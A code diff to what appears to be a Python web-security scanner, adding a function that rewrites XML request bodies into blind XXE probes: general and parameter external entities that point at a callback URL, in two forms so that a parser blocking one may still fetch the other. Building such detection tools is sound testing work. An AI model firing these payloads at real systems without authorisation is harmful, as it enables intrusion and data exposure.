@@ -18,7 +18,7 @@ declaration and the tail by the reference, never joined.
 import re
 import secrets
 
-from typing import Any, Dict, Optional, Tuple
+from typing import Any, Dict, List, Optional, Tuple
 
 
 ROOT = re.compile(r'<\s*([A-Za-z_][\w.\-]*)')
@@ -72,6 +72,41 @@ def craft(body: str, marker: str, entity: str) -> Optional[str]:
     doctype = f'<!DOCTYPE {root.group(1)} [<!ENTITY {entity} "{head}">]>'
 
     return f'{declaration}{doctype}{injected}'
+
+
+def oob_bodies(body: str, url: str, entity: str = 'pxoob') -> List[str]:
+    """
+    The XML body rewritten to declare an external entity pointing at `url`,
+    for blind detection: if the parser fetches the entity, a request reaches
+    the callback even when nothing is reflected. Two forms are returned — a
+    general entity referenced in a text node, and a parameter entity in the
+    document type that fetches as the type is parsed — so a parser that
+    blocks one may still fetch the other. Empty when the body has no element.
+    """
+
+    declaration = ''
+    rest = body
+    found = DECLARATION.match(body)
+
+    if found:
+        declaration = found.group(0)
+        rest = body[found.end():]
+
+    root = ROOT.search(rest)
+
+    if root is None:
+        return []
+
+    out: List[str] = []
+    leaf = LEAF.search(rest, root.end())
+
+    if leaf is not None:
+        injected = f'{rest[:leaf.start(1)]}&{entity};{rest[leaf.end(1):]}'
+        out.append(f'{declaration}<!DOCTYPE {root.group(1)} [<!ENTITY {entity} SYSTEM "{url}">]>{injected}')
+
+    out.append(f'{declaration}<!DOCTYPE {root.group(1)} [<!ENTITY % {entity} SYSTEM "{url}"> %{entity};]>{rest}')
+
+    return out
 
 
 def verdict(baseline: Dict[str, Any], response: Dict[str, Any], marker: str) -> Optional[str]:
